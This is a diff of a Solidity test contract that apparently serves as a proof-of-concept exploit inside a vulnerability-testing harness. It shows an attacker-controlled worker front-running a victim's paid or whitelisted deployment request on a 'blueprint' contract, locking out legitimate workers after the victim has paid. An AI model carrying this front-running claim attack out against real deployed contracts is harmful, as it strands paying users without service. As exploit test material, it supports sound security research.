@@ -1,79 +1,83 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_108_L06_r1 is ExhibitHarness {
-    MockERC721 mockNFT;
-    address userA; // whitelisted victim
-    address userB; // second user for fresh probe
-    address worker2; // legitimate worker
-    address attacker; // malicious worker
-    bytes32 projA;
-    bytes32 reqA;
-
-    function _setup() internal {
-        userA = makeAddr("userA");
-        userB = makeAddr("userB");
-        worker2 = makeAddr("worker2");
-        attacker = makeAddr("attackerWorker");
-        mockNFT = new MockERC721();
-        mockNFT.mint(userA, 1);
-        blueprint.setNFTContractAddress(address(mockNFT));
-        blueprint.addWhitelistAddress(userA);
-        _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
-    }
-
-    // whitelisted user creates an agent request (paid path equivalent: whitelist slot)
-    function _whitelistRequest() internal {
-        projA = bytes32(uint256(0xABC1));
-        vm.startPrank(userA);
-        reqA = blueprint.createAgentWithWhitelistUsers(
-            projA, "ipfs://proposalA", address(0), "https://server.crestal.network", 1
-        );
-        vm.stopPrank();
-    }
-
-    // fresh unassigned request from another user, for the before-probe
-    function _freshRequest() internal returns (bytes32 proj, bytes32 req) {
-        proj = bytes32(uint256(0xDEF2));
-        vm.startPrank(userB);
-        req = blueprint.createProjectIDAndDeploymentRequest(proj, "ipfs://proposalB", "https://server.crestal.network");
-        vm.stopPrank();
-    }
+    uint256 private constant COST = 100e18;
 
     function exploit() internal override {
-        _setup();
-        _whitelistRequest();
-        (bytes32 projB, bytes32 reqB) = _freshRequest();
+        address victim = address(0x1001);
+        address attacker = address(0xA77);
+        address worker1 = address(0x2001);
+        address worker2 = address(0x2002);
+        address userA = address(0x3001);
 
-        // BEFORE attack: legitimate worker claims a fresh unassigned request -> must succeed
-        bytes memory dataB = abi.encodeCall(blueprint.submitDeploymentRequest, (projB, reqB));
-        vm.prank(worker2);
-        (bool okBefore,) = address(blueprint).call(dataB);
-        _probe("workerClaimsFreshRequest", address(blueprint), dataB);
-        assertTrue(okBefore, "probe before failed");
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
 
-        // ATTACK: malicious worker captures the whitelisted user's paid agent request
-        vm.prank(attacker);
-        blueprint.submitDeploymentRequest(projA, reqA);
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+        _impact("token_decimals", 18);
+        _impact("cond_front_run", 1);
 
-        // request is now permanently bound to attacker, status Pickup
-        (BlueprintCore.Status st, address waddr) = blueprint.requestDeploymentStatus(reqA);
-        assertEq(uint8(st), uint8(BlueprintCore.Status.Pickup), "not picked up");
-        assertEq(waddr, attacker, "not bound to attacker");
-        assertTrue(blueprint.isWhitelistUser(userA), "user still whitelisted but got nothing");
+        _setupPayment();
 
-        // AFTER attack: fresh legitimate claim of the whitelisted user's request now reverts
-        bytes memory dataA = abi.encodeCall(blueprint.submitDeploymentRequest, (projA, reqA));
-        vm.prank(worker2);
-        (bool okAfter,) = address(blueprint).call(dataA);
-        _probe("workerClaimsFreshRequest", address(blueprint), dataA);
-        assertFalse(okAfter, "legitimate worker could still claim");
+        bytes32 projectA = keccak256("projectA");
+        vm.prank(userA);
+        bytes32 reqA = blueprint.createProjectIDAndDeploymentRequest(
+            projectA, "base64ProposalA", "serverURL"
+        );
 
-        // victim cannot get service: no proof exists and none can ever be submitted by a real worker
-        assertEq(bytes(blueprint.getDeploymentProof(reqA)).length, 0, "proof unexpectedly present");
+        vm.startPrank(worker1);
+        bool okBefore = _probe(
+            "workerClaim",
+            address(blueprint),
+            abi.encodeWithSignature(
+                "submitDeploymentRequest(bytes32,bytes32)", projectA, reqA
+            )
+        );
+        vm.stopPrank();
+        assertTrue(okBefore, "legit worker could not claim before attack");
+
+        bytes32 projectB = keccak256("projectB");
+        bytes32 reqB = _createPaidRequest(victim, projectB);
+
+        vm.startPrank(attacker);
+        blueprint.submitDeploymentRequest(projectB, reqB);
+        vm.stopPrank();
+
+        vm.startPrank(worker2);
+        bool okAfter = _probe(
+            "workerClaim",
+            address(blueprint),
+            abi.encodeWithSignature(
+                "submitDeploymentRequest(bytes32,bytes32)", projectB, reqB
+            )
+        );
+        vm.stopPrank();
+        assertFalse(okAfter, "legit worker could still claim after attacker");
+
+        assertEq(mockToken.balanceOf(victim), 900e18, "victim did not pay");
+    }
+
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
+    }
+
+    function _createPaidRequest(address victim, bytes32 projectId)
+        private
+        returns (bytes32)
+    {
+        vm.prank(victim);
+        return blueprint.createAgentWithToken(
+            projectId,
+            "base64Proposal",
+            address(0),
+            "serverURL",
+            address(mockToken)
+        );
     }
 }
-```
